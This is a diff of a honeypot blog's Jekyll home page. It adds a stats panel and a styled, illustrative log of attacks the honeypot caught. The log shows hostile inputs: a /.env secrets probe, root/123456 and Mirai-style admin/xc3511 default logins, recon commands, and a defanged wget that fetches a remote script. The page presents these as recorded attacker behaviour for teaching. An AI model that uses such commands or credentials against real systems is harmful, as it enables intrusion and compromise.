@@ -1,4 +1,32 @@
 ---
 layout: home
-author_profile: true
+author_profile: false
+entries_layout: grid
+classes: wide
+title: "Sticky Trap"
+header:
+  overlay_image: /assets/images/posts/header-hex.png
+  overlay_filter: 0.25
+  actions:
+    - label: "Read the first post →"
+      url: "/honeypot-diaries/building-a-honeypot-lab/"
+excerpt: "I put fake servers on the internet and let them get attacked for 30 days. These are my field notes: who came, how fast, and what they tried."
 ---
+
+<div class="st-stats">
+  <div class="st-stat"><b>27 min</b><span>until the first attacker found it</span></div>
+  <div class="st-stat"><b>730+</b><span>attacker IPs in the first 3 days</span></div>
+  <div class="st-stat"><b>94</b><span>malware files caught (never run)</span></div>
+  <div class="st-stat"><b>3</b><span>traps: SSH/Telnet · web · databases &amp; RDP</span></div>
+</div>
+
+<div class="st-term" aria-label="Example of what the honeypot records">
+  <div class="t-title">honeypot.log · illustrative replay of real event types</div>
+  <div class="line"><span class="ts">19:02:11</span> <span class="hl">web</span>   GET /.env                        <span class="bad">← bait taken</span></div>
+  <div class="line"><span class="ts">19:10:47</span> <span class="hl">ssh</span>   login root / 123456              <span class="ok">accepted (it's a trap)</span></div>
+  <div class="line"><span class="ts">19:10:49</span> <span class="hl">ssh</span>   $ uname -a; cat /proc/cpuinfo    <span class="ts">recon</span></div>
+  <div class="line"><span class="ts">19:10:52</span> <span class="hl">ssh</span>   $ wget hxxp://[redacted]/x.sh    <span class="bad">saved · hashed · never run</span></div>
+  <div class="line"><span class="ts">22:09:03</span> <span class="hl">telnet</span> login admin / xc3511            <span class="ts">Mirai-style default</span></div>
+  <div class="line"><span class="ts">22:14:30</span> <span class="hl">rdp</span>   connection from a scanner         <span class="ts">×3,000 per hour</span></div>
+  <div class="line"><span class="ts">22:15:00</span> <span class="ok">✓ every event logged</span> <span class="cursor"></span></div>
+</div>
